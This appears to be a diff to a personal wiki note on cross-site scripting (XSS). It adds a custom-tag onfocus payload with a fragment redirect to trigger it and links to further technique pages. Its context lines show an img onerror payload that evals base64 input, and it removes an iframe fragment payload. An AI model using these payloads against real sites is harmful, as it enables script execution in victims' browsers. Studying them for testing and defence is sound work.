@@ -17,10 +17,13 @@ A [[Security Vulnerability|Vulnerability]] that allows injection of javascript f
 ```js
 <img src="x" onerror="eval(atob("YOURBASE64HERE"))>
 ```
-# IFrame XSS with Fragment Identifier
-- If you want to redirect and also include [[Fragment Identifier]] as well.
-```js
-<iframe src="https://yoursite/#" onload="this.src+='stuff-after-fragment'"></iframe>
+# XSS via Custom Tag
+```
+<customtag onfocus="alert(1)" tabindex="1" id="x"></customtag>
+```
+You must also force them to focus on it with `#x` as a url fragment
+```html
+<script> location = "https://site.com#x" </script>
 ```
 # Techniques
 - [[XSS Evasion Techniques]]
@@ -38,6 +41,9 @@ A [[Security Vulnerability|Vulnerability]] that allows injection of javascript f
 - [[Angular ng-app XSS]]
 - [[Eval XSS]]
 - [[XSS Input Autofocus XSS]]
+- [[XSS Replace Bypass]]
+- [[IFrame XSS Redirect]]
+- [[XSS By Canonical Link]]
 # Remediation
 - Disabling all javascript. May be unpleasant as most webpages require javascript to function
 - Setup input validation
